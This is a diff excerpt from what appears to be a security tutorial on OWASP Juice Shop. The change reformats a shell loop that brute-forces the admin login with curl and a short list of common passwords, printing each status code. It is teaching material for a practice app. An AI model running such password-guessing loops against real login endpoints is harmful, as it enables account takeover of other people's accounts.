@@ -41,7 +41,8 @@ The application responds with `HTTP 401 Unauthorized` (and the message `Invalid 
 An attacker does not know the password but can try many passwords in a short time. The following command simulates such a brute-force attack using a small password list, printing the HTTP status code of each login attempt:
 
 ```shell
-for password in 123456 password qwerty letmein admin admin1 admin12 admin123; do
+for password in 123456 password qwerty letmein \
+    admin admin1 admin12 admin123; do
   echo "${password}: $(curl -s -o /dev/null -w '%{http_code}' \
     -H "Content-Type: application/json" \
     -d "{\"email\":\"admin@juice-sh.op\",\"password\":\"${password}\"}" \
